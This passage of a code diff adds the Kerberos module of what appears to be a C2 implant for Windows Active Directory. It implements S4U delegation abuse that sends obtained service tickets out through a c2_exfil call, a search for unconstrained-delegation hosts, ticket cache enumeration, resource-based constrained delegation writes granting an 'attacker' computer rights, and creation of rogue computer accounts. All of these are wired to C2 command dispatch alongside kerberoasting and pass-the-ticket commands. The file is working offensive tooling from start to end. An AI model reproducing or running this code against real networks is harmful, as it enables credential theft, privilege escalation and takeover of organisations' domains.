+static void do_s4u(const char *args) {
+    char target_user[128] = {0};
+    char target_spn[256] = {0};
+    const char *sp = strchr(args, ' ');
+    if (!sp) {
+        krb_append("{\"error\":\"Usage: s4u <user> <SPN>\"}\n");
+        krb_flush();
+        return;
+    }
+    int nlen = (int)(sp - args);
+    if (nlen > 127) nlen = 127;
+    memcpy(target_user, args, nlen);
+    while (*sp == ' ') sp++;
+    strncpy(target_spn, sp, 255);
+
+    CredHandle cred;
+    TimeStamp ts;
+    SECURITY_STATUS ss;
+
+    ss = AcquireCredentialsHandleA(NULL, "Kerberos", SECPKG_CRED_OUTBOUND,
+                                    NULL, NULL, NULL, NULL, &cred, &ts);
+    if (ss != SEC_E_OK) {
+        krb_append("{\"error\":\"AcquireCredentialsHandle failed: 0x%08lx\"}\n", ss);
+        krb_flush();
+        return;
+    }
+
+    /* S4U2Self: get a service ticket for target_user to ourselves */
+    CtxtHandle s4u_self_ctx;
+    SecBufferDesc out_desc;
+    SecBuffer out_buf;
+    out_buf.cbBuffer = 65536;
+    out_buf.BufferType = SECBUFFER_TOKEN;
+    out_buf.pvBuffer = malloc(65536);
+    out_desc.ulVersion = SECBUFFER_VERSION;
+    out_desc.cBuffers = 1;
+    out_desc.pBuffers = &out_buf;
+
+    ULONG ctx_attr = 0;
+    wchar_t target_w[128] = {0};
+    MultiByteToWideChar(CP_ACP, 0, target_user, -1, target_w, 128);
+
+    SEC_WINNT_AUTH_IDENTITY_EXW s4u_id;
+    memset(&s4u_id, 0, sizeof(s4u_id));
+    s4u_id.Version = SEC_WINNT_AUTH_IDENTITY_VERSION;
+    s4u_id.Length = sizeof(s4u_id);
+    s4u_id.User = (unsigned short *)target_w;
+    s4u_id.UserLength = (ULONG)wcslen(target_w);
+    s4u_id.Flags = SEC_WINNT_AUTH_IDENTITY_UNICODE;
+
+    ss = InitializeSecurityContextA(&cred, NULL, NULL,
+        ISC_REQ_ALLOCATE_MEMORY | ISC_REQ_DELEGATE,
+        0, SECURITY_NATIVE_DREP,
+        NULL, 0, &s4u_self_ctx, &out_desc, &ctx_attr, &ts);
+
+    if (ss != SEC_E_OK && ss != SEC_I_CONTINUE_NEEDED) {
+        krb_append("{\"error\":\"S4U2Self InitializeSecurityContext failed: 0x%08lx\"}\n", ss);
+        free(out_buf.pvBuffer);
+        FreeCredentialsHandle(&cred);
+        krb_flush();
+        return;
+    }
+
+    /* S4U2Proxy: use the S4U2Self ticket to get a service ticket for target_spn */
+    SecBufferDesc in_desc;
+    SecBuffer in_buf;
+    in_buf.cbBuffer = out_buf.cbBuffer;
+    in_buf.BufferType = SECBUFFER_TOKEN;
+    in_buf.pvBuffer = out_buf.pvBuffer;
+    in_desc.ulVersion = SECBUFFER_VERSION;
+    in_desc.cBuffers = 1;
+    in_desc.pBuffers = &in_buf;
+
+    SecBuffer out2_buf;
+    SecBufferDesc out2_desc;
+    out2_buf.cbBuffer = 65536;
+    out2_buf.BufferType = SECBUFFER_TOKEN;
+    out2_buf.pvBuffer = malloc(65536);
+    out2_desc.ulVersion = SECBUFFER_VERSION;
+    out2_desc.cBuffers = 1;
+    out2_desc.pBuffers = &out2_buf;
+
+    CtxtHandle proxy_ctx;
+    ss = InitializeSecurityContextA(&cred, &s4u_self_ctx, (char *)target_spn,
+        ISC_REQ_ALLOCATE_MEMORY | ISC_REQ_MUTUAL_AUTH,
+        0, SECURITY_NATIVE_DREP,
+        &in_desc, 0, &proxy_ctx, &out2_desc, &ctx_attr, &ts);
+
+    if (ss == SEC_E_OK || ss == SEC_I_CONTINUE_NEEDED) {
+        krb_append("{\"type\":\"s4u\",\"user\":\"%s\",\"spn\":\"%s\","
+                   "\"status\":\"success\",\"ticket_size\":%lu}\n",
+                   target_user, target_spn, out2_buf.cbBuffer);
+        c2_exfil("S4U_TICKET", (char *)out2_buf.pvBuffer, out2_buf.cbBuffer);
+        DeleteSecurityContext(&proxy_ctx);
+    } else {
+        krb_append("{\"type\":\"s4u\",\"user\":\"%s\",\"spn\":\"%s\","
+                   "\"status\":\"failed\",\"error\":\"0x%08lx\"}\n",
+                   target_user, target_spn, ss);
+    }
+
+    free(out_buf.pvBuffer);
+    free(out2_buf.pvBuffer);
+    DeleteSecurityContext(&s4u_self_ctx);
+    FreeCredentialsHandle(&cred);
+    krb_flush();
+}
+
+/* ── Gap 79: Unconstrained Delegation Abuse ── */
+
+static void do_find_unconstrained(void) {
+    if (krb_ldap_connect() != 0) {
+        krb_append("{\"error\":\"LDAP connect failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    char *attrs[] = { "sAMAccountName", "userAccountControl",
+                      "distinguishedName", NULL };
+    char filter[] = "(userAccountControl:1.2.840.113556.1.4.803:=524288)";
+    LDAPMessage *res = NULL;
+    ULONG rc = ldap_search_sA(krb_ldap, krb_base_dn, LDAP_SCOPE_SUBTREE,
+                               filter, attrs, 0, &res);
+    if (rc != LDAP_SUCCESS) {
+        krb_append("{\"error\":\"LDAP search failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    krb_append("{\"type\":\"unconstrained_delegation\",\"results\":[");
+    int first = 1;
+    for (LDAPMessage *e = ldap_first_entry(krb_ldap, res); e;
+         e = ldap_next_entry(krb_ldap, e)) {
+        char **vals = ldap_get_valuesA(krb_ldap, e, "sAMAccountName");
+        if (!vals || !vals[0]) { ldap_value_freeA(vals); continue; }
+        if (!first) krb_append(",");
+        first = 0;
+        char **dn_vals = ldap_get_valuesA(krb_ldap, e, "distinguishedName");
+        krb_append("{\"account\":\"%s\",\"dn\":\"%s\"}",
+                   vals[0], (dn_vals && dn_vals[0]) ? dn_vals[0] : "");
+        ldap_value_freeA(vals);
+        if (dn_vals) ldap_value_freeA(dn_vals);
+    }
+    ldap_msgfree(res);
+    krb_append("]}\n");
+    krb_flush();
+}
+
+static void do_monitor_tgts(void) {
+    typedef NTSTATUS (NTAPI *fn_LsaConnUntr_KRB)(PHANDLE);
+    typedef NTSTATUS (NTAPI *fn_LsaLookupAuthPackage)(HANDLE, PLSA_STRING, PULONG);
+    typedef NTSTATUS (NTAPI *fn_LsaCallAuthPkg)(HANDLE, PVOID, ULONG,
+                                                 PVOID *, PULONG, PNTSTATUS);
+
+    HMODULE hSec = GetModuleHandleA("secur32.dll");
+    if (!hSec) hSec = LoadLibraryA("secur32.dll");
+    if (!hSec) {
+        krb_append("{\"error\":\"Cannot load secur32.dll\"}\n");
+        krb_flush();
+        return;
+    }
+
+    fn_LsaConnUntr_KRB pConnect =
+        (fn_LsaConnUntr_KRB)GetProcAddress(hSec, "LsaConnectUntrusted");
+    fn_LsaLookupAuthPackage pLookup =
+        (fn_LsaLookupAuthPackage)GetProcAddress(hSec, "LsaLookupAuthenticationPackage");
+    fn_LsaCallAuthPkg pCall =
+        (fn_LsaCallAuthPkg)GetProcAddress(hSec, "LsaCallAuthenticationPackage");
+
+    if (!pConnect || !pLookup || !pCall) {
+        krb_append("{\"error\":\"Missing LSA functions\"}\n");
+        krb_flush();
+        return;
+    }
+
+    HANDLE lsa_h = NULL;
+    NTSTATUS st = pConnect(&lsa_h);
+    if (st != 0) {
+        krb_append("{\"error\":\"LsaConnectUntrusted failed: 0x%08lx\"}\n", st);
+        krb_flush();
+        return;
+    }
+
+    LSA_STRING pkg_name;
+    pkg_name.Buffer = "Kerberos";
+    pkg_name.Length = 8;
+    pkg_name.MaximumLength = 9;
+    ULONG auth_pkg = 0;
+    pLookup(lsa_h, &pkg_name, &auth_pkg);
+
+    #ifndef KERB_QUERY_TKT_CACHE_REQUEST
+    #define KERB_QUERY_TKT_CACHE_REQUEST 0x0E
+    #endif
+
+    typedef struct {
+        ULONG MessageType;
+        LUID  LogonId;
+    } KERB_QUERY_CACHE_REQ;
+
+    typedef struct {
+        UNICODE_STRING ServerName;
+        UNICODE_STRING RealmName;
+        LARGE_INTEGER  StartTime;
+        LARGE_INTEGER  EndTime;
+        LARGE_INTEGER  RenewTime;
+        LONG           EncryptionType;
+        ULONG          TicketFlags;
+    } KERB_TICKET_CACHE_INFO;
+
+    typedef struct {
+        ULONG MessageType;
+        ULONG CountOfTickets;
+        KERB_TICKET_CACHE_INFO Tickets[1];
+    } KERB_QUERY_CACHE_RESP;
+
+    KERB_QUERY_CACHE_REQ req;
+    memset(&req, 0, sizeof(req));
+    req.MessageType = KERB_QUERY_TKT_CACHE_REQUEST;
+
+    KERB_QUERY_CACHE_RESP *resp = NULL;
+    ULONG resp_len = 0;
+    NTSTATUS sub_status = 0;
+
+    st = pCall(lsa_h, &req, sizeof(req), (PVOID *)&resp, &resp_len, &sub_status);
+    if (st != 0 || !resp) {
+        krb_append("{\"error\":\"LsaCallAuthenticationPackage failed: 0x%08lx\"}\n", st);
+        LsaDeregisterLogonProcess(lsa_h);
+        krb_flush();
+        return;
+    }
+
+    krb_append("{\"type\":\"cached_tickets\",\"count\":%lu,\"tickets\":[",
+               resp->CountOfTickets);
+    for (ULONG i = 0; i < resp->CountOfTickets; i++) {
+        KERB_TICKET_CACHE_INFO *t = &resp->Tickets[i];
+        char server[512] = {0}, realm[256] = {0};
+        WideCharToMultiByte(CP_ACP, 0, t->ServerName.Buffer,
+                            t->ServerName.Length / 2, server, 511, NULL, NULL);
+        WideCharToMultiByte(CP_ACP, 0, t->RealmName.Buffer,
+                            t->RealmName.Length / 2, realm, 255, NULL, NULL);
+        if (i > 0) krb_append(",");
+        krb_append("{\"server\":\"%s\",\"realm\":\"%s\",\"enc\":%ld,\"flags\":\"0x%08lx\"}",
+                   server, realm, t->EncryptionType, t->TicketFlags);
+    }
+    krb_append("]}\n");
+
+    LsaFreeReturnBuffer(resp);
+    CloseHandle(lsa_h);
+    krb_flush();
+}
+
+/* ── Gap 80: Resource-Based Constrained Delegation (RBCD) ── */
+
+static void do_rbcd_set(const char *args) {
+    char target_computer[256] = {0};
+    char fake_computer[128] = {0};
+    const char *sp = strchr(args, ' ');
+    if (!sp) {
+        krb_append("{\"error\":\"Usage: rbcd <target$> <attacker$>\"}\n");
+        krb_flush();
+        return;
+    }
+    int tlen = (int)(sp - args);
+    if (tlen > 255) tlen = 255;
+    memcpy(target_computer, args, tlen);
+    while (*sp == ' ') sp++;
+    strncpy(fake_computer, sp, 127);
+
+    if (krb_ldap_connect() != 0) {
+        krb_append("{\"error\":\"LDAP connect failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    /* Resolve attacker computer SID */
+    char filter[512];
+    snprintf(filter, sizeof(filter), "(sAMAccountName=%s)", fake_computer);
+    char *sid_attrs[] = { "objectSid", NULL };
+    LDAPMessage *sid_res = NULL;
+    ULONG rc = ldap_search_sA(krb_ldap, krb_base_dn, LDAP_SCOPE_SUBTREE,
+                               filter, sid_attrs, 0, &sid_res);
+    if (rc != LDAP_SUCCESS || !sid_res) {
+        krb_append("{\"error\":\"Cannot find attacker computer %s\"}\n", fake_computer);
+        krb_flush();
+        return;
+    }
+
+    LDAPMessage *sid_entry = ldap_first_entry(krb_ldap, sid_res);
+    struct berval **sid_vals = sid_entry ?
+        ldap_get_values_lenA(krb_ldap, sid_entry, "objectSid") : NULL;
+    if (!sid_vals || !sid_vals[0]) {
+        ldap_msgfree(sid_res);
+        krb_append("{\"error\":\"Cannot read SID for %s\"}\n", fake_computer);
+        krb_flush();
+        return;
+    }
+
+    unsigned char *raw_sid = (unsigned char *)sid_vals[0]->bv_val;
+    ULONG raw_sid_len = (ULONG)sid_vals[0]->bv_len;
+
+    /* Build security descriptor: DACL with single ACE allowing attacker */
+    unsigned char sd_buf[512];
+    memset(sd_buf, 0, sizeof(sd_buf));
+
+    /* SECURITY_DESCRIPTOR (self-relative) header */
+    sd_buf[0] = 1;   /* revision */
+    sd_buf[1] = 0;
+    /* control: SE_DACL_PRESENT | SE_SELF_RELATIVE */
+    sd_buf[2] = 0x04 | 0x80;
+    sd_buf[3] = 0x00;
+    /* OffsetOwner, OffsetGroup = 0 (not set) */
+    /* OffsetSacl = 0 */
+    /* OffsetDacl at offset 16 */
+    DWORD dacl_off = 20;
+    memcpy(sd_buf + 16, &dacl_off, 4);
+
+    unsigned char *dacl = sd_buf + dacl_off;
+    ULONG ace_size = 8 + raw_sid_len;
+    ULONG acl_size = 8 + ace_size;
+
+    /* ACL header */
+    dacl[0] = 2;  /* revision */
+    dacl[1] = 0;
+    memcpy(dacl + 2, &acl_size, 2);
+    WORD ace_count = 1;
+    memcpy(dacl + 4, &ace_count, 2);
+
+    /* ACCESS_ALLOWED_ACE */
+    unsigned char *ace = dacl + 8;
+    ace[0] = 0;   /* ACCESS_ALLOWED_ACE_TYPE */
+    ace[1] = 0;
+    memcpy(ace + 2, &ace_size, 2);
+    DWORD mask = 0x000F01FF;  /* GENERIC_ALL */
+    memcpy(ace + 4, &mask, 4);
+    memcpy(ace + 8, raw_sid, raw_sid_len);
+
+    ULONG sd_total = dacl_off + acl_size;
+
+    /* Find target computer DN */
+    snprintf(filter, sizeof(filter), "(sAMAccountName=%s)", target_computer);
+    char *dn_attrs[] = { "distinguishedName", NULL };
+    LDAPMessage *tgt_res = NULL;
+    rc = ldap_search_sA(krb_ldap, krb_base_dn, LDAP_SCOPE_SUBTREE,
+                         filter, dn_attrs, 0, &tgt_res);
+    if (rc != LDAP_SUCCESS || !tgt_res) {
+        ldap_value_free_len(sid_vals);
+        ldap_msgfree(sid_res);
+        krb_append("{\"error\":\"Cannot find target %s\"}\n", target_computer);
+        krb_flush();
+        return;
+    }
+
+    LDAPMessage *tgt_entry = ldap_first_entry(krb_ldap, tgt_res);
+    char *target_dn = tgt_entry ? ldap_get_dnA(krb_ldap, tgt_entry) : NULL;
+    if (!target_dn) {
+        ldap_value_free_len(sid_vals);
+        ldap_msgfree(sid_res);
+        ldap_msgfree(tgt_res);
+        krb_append("{\"error\":\"Cannot get target DN\"}\n");
+        krb_flush();
+        return;
+    }
+
+    /* Modify msDS-AllowedToActOnBehalfOfOtherIdentity */
+    struct berval sd_berval;
+    sd_berval.bv_val = (char *)sd_buf;
+    sd_berval.bv_len = sd_total;
+    struct berval *sd_vals_arr[2] = { &sd_berval, NULL };
+
+    LDAPModA mod;
+    mod.mod_op = LDAP_MOD_REPLACE | LDAP_MOD_BVALUES;
+    mod.mod_type = "msDS-AllowedToActOnBehalfOfOtherIdentity";
+    mod.mod_vals.modv_bvals = sd_vals_arr;
+    LDAPModA *mods[2] = { &mod, NULL };
+
+    rc = ldap_modify_sA(krb_ldap, target_dn, mods);
+
+    krb_append("{\"type\":\"rbcd\",\"target\":\"%s\",\"attacker\":\"%s\","
+               "\"status\":\"%s\"}\n",
+               target_computer, fake_computer,
+               rc == LDAP_SUCCESS ? "set" : "failed");
+
+    ldap_memfreeA(target_dn);
+    ldap_value_free_len(sid_vals);
+    ldap_msgfree(sid_res);
+    ldap_msgfree(tgt_res);
+    krb_flush();
+}
+
+static void do_rbcd_clear(const char *target) {
+    if (krb_ldap_connect() != 0) {
+        krb_append("{\"error\":\"LDAP connect failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    char filter[512];
+    snprintf(filter, sizeof(filter), "(sAMAccountName=%s)", target);
+    char *attrs[] = { "distinguishedName", NULL };
+    LDAPMessage *res = NULL;
+    ULONG rc = ldap_search_sA(krb_ldap, krb_base_dn, LDAP_SCOPE_SUBTREE,
+                               filter, attrs, 0, &res);
+    if (rc != LDAP_SUCCESS || !res) {
+        krb_append("{\"error\":\"Cannot find %s\"}\n", target);
+        krb_flush();
+        return;
+    }
+
+    LDAPMessage *entry = ldap_first_entry(krb_ldap, res);
+    char *dn = entry ? ldap_get_dnA(krb_ldap, entry) : NULL;
+    if (!dn) {
+        ldap_msgfree(res);
+        krb_append("{\"error\":\"Cannot get DN\"}\n");
+        krb_flush();
+        return;
+    }
+
+    char *empty_vals[1] = { NULL };
+    LDAPModA mod_del;
+    mod_del.mod_op = LDAP_MOD_DELETE;
+    mod_del.mod_type = "msDS-AllowedToActOnBehalfOfOtherIdentity";
+    mod_del.mod_vals.modv_strvals = empty_vals;
+    LDAPModA *mods[2] = { &mod_del, NULL };
+
+    rc = ldap_modify_sA(krb_ldap, dn, mods);
+    krb_append("{\"type\":\"rbcd_clear\",\"target\":\"%s\","
+               "\"status\":\"%s\"}\n",
+               target, rc == LDAP_SUCCESS ? "cleared" : "failed");
+
+    ldap_memfreeA(dn);
+    ldap_msgfree(res);
+    krb_flush();
+}
+
+static void do_add_computer(const char *args) {
+    char comp_name[64] = {0};
+    char comp_pass[128] = {0};
+    const char *sp = strchr(args, ' ');
+    if (sp) {
+        int nlen = (int)(sp - args);
+        if (nlen > 63) nlen = 63;
+        memcpy(comp_name, args, nlen);
+        while (*sp == ' ') sp++;
+        strncpy(comp_pass, sp, 127);
+    } else {
+        strncpy(comp_name, args, 63);
+        for (int i = 0; i < 16; i++)
+            comp_pass[i] = 'A' + (rand() % 26);
+    }
+
+    /* Ensure $ suffix */
+    size_t clen = strlen(comp_name);
+    if (clen > 0 && comp_name[clen - 1] != '$' && clen < 63) {
+        comp_name[clen] = '$';
+        comp_name[clen + 1] = '\0';
+    }
+
+    if (krb_ldap_connect() != 0) {
+        krb_append("{\"error\":\"LDAP connect failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    /* Find Computers container */
+    char comp_dn[1024];
+    snprintf(comp_dn, sizeof(comp_dn), "CN=%.*s,CN=Computers,%s",
+             (int)(strlen(comp_name) - 1), comp_name, krb_base_dn);
+
+    char *oc_vals[] = { "top", "person", "organizationalPerson", "user", "computer", NULL };
+    char *sam_vals[] = { comp_name, NULL };
+    char uac_str[16]; snprintf(uac_str, sizeof(uac_str), "%d", 4096);
+    char *uac_vals[] = { uac_str, NULL };
+    char *dns_name = comp_name;
+    char *dns_vals[] = { dns_name, NULL };
+    wchar_t pass_w[256] = {0};
+    MultiByteToWideChar(CP_ACP, 0, comp_pass, -1, pass_w, 256);
+    char pass_quoted[516];
+    int pq_len = 0;
+    pass_quoted[pq_len++] = '"';
+    int pw = (int)wcslen(pass_w);
+    memcpy(pass_quoted + pq_len, pass_w, pw * 2);
+    pq_len += pw * 2;
+    pass_quoted[pq_len++] = '"';
+    pass_quoted[pq_len++] = '\0';
+    struct berval pass_bv;
+    pass_bv.bv_val = pass_quoted;
+    pass_bv.bv_len = pq_len - 1;
+    struct berval *pass_bvals[] = { &pass_bv, NULL };
+
+    LDAPModA mod_oc   = { LDAP_MOD_ADD, "objectClass", { .modv_strvals = oc_vals } };
+    LDAPModA mod_sam  = { LDAP_MOD_ADD, "sAMAccountName", { .modv_strvals = sam_vals } };
+    LDAPModA mod_uac  = { LDAP_MOD_ADD, "userAccountControl", { .modv_strvals = uac_vals } };
+    LDAPModA mod_pass = { LDAP_MOD_ADD | LDAP_MOD_BVALUES, "unicodePwd", { .modv_bvals = pass_bvals } };
+    LDAPModA *mods[] = { &mod_oc, &mod_sam, &mod_uac, &mod_pass, NULL };
+
+    ULONG rc = ldap_add_sA(krb_ldap, comp_dn, mods);
+    krb_append("{\"type\":\"add_computer\",\"name\":\"%s\",\"password\":\"%s\","
+               "\"status\":\"%s\"}\n",
+               comp_name, comp_pass,
+               rc == LDAP_SUCCESS ? "created" : "failed");
+    krb_flush();
+}
+
+#endif /* _WIN32 */
+
+/* ── built-in tool entry point ── */
+
+void bt_kerberos(const char *subcmd) {
+#ifdef _WIN32
+    if (!subcmd || !subcmd[0]) return;
+    if (strcmp(subcmd, "roast") == 0 || strcmp(subcmd, "kerberoast") == 0) {
+        do_kerberoast();
+    } else if (strcmp(subcmd, "asrep") == 0 || strcmp(subcmd, "asreproast") == 0) {
+        do_asreproast();
+    } else if (strcmp(subcmd, "tickets") == 0) {
+        do_dump_tickets();
+    } else if (strncmp(subcmd, "ptt ", 4) == 0) {
+        do_ptt(subcmd + 4);
+    } else if (strncmp(subcmd, "shadow ", 7) == 0) {
+        do_shadow_creds(subcmd + 7);
+    } else if (strncmp(subcmd, "unshadow ", 9) == 0) {
+        do_remove_shadow_creds(subcmd + 9);
+    } else if (strcmp(subcmd, "find_constrained") == 0) {
+        do_find_constrained();
+    } else if (strncmp(subcmd, "s4u ", 4) == 0) {
+        do_s4u(subcmd + 4);
+    } else if (strcmp(subcmd, "find_unconstrained") == 0) {
+        do_find_unconstrained();
+    } else if (strcmp(subcmd, "monitor_tgts") == 0) {
+        do_monitor_tgts();
+    } else if (strncmp(subcmd, "rbcd ", 5) == 0) {
+        do_rbcd_set(subcmd + 5);
+    } else if (strncmp(subcmd, "rbcd_clear ", 11) == 0) {
+        do_rbcd_clear(subcmd + 11);
+    } else if (strncmp(subcmd, "addcomputer ", 12) == 0) {
+        do_add_computer(subcmd + 12);
+    }
+#endif
+}
+
+/* ── trigger (C2 command dispatch) ── */
+
+void mod_kerberos_trigger(const char *host, int port) {
+    (void)host; (void)port;
+#ifdef _WIN32
+    const char *arg = c2_cmd_get_arg();
+    if (!arg || !arg[0]) return;
+
+    if (strcmp(arg, "kerberoast") == 0) {
+        do_kerberoast();
+    } else if (strcmp(arg, "asreproast") == 0) {
+        do_asreproast();
+    } else if (strcmp(arg, "tickets") == 0) {
+        do_dump_tickets();
+    } else if (strncmp(arg, "ptt:", 4) == 0) {
+        do_ptt(arg + 4);
+    } else if (strncmp(arg, "shadow:", 7) == 0) {
+        do_shadow_creds(arg + 7);
+    } else if (strncmp(arg, "unshadow:", 9) == 0) {
+        do_remove_shadow_creds(arg + 9);
+    } else if (strcmp(arg, "find_constrained") == 0) {
+        do_find_constrained();
+    } else if (strncmp(arg, "s4u:", 4) == 0) {
+        do_s4u(arg + 4);
+    } else if (strcmp(arg, "find_unconstrained") == 0) {
+        do_find_unconstrained();
+    } else if (strcmp(arg, "monitor_tgts") == 0) {
+        do_monitor_tgts();
+    } else if (strncmp(arg, "rbcd:", 5) == 0) {
+        do_rbcd_set(arg + 5);
+    } else if (strncmp(arg, "rbcd_clear:", 11) == 0) {
+        do_rbcd_clear(arg + 11);
+    } else if (strncmp(arg, "addcomputer:", 12) == 0) {
+        do_add_computer(arg + 12);
+    }
+#endif
+}
+
+int mod_kerberos_tick(const char *host, int port) {
+    (void)host; (void)port;
+    return 0;
+}
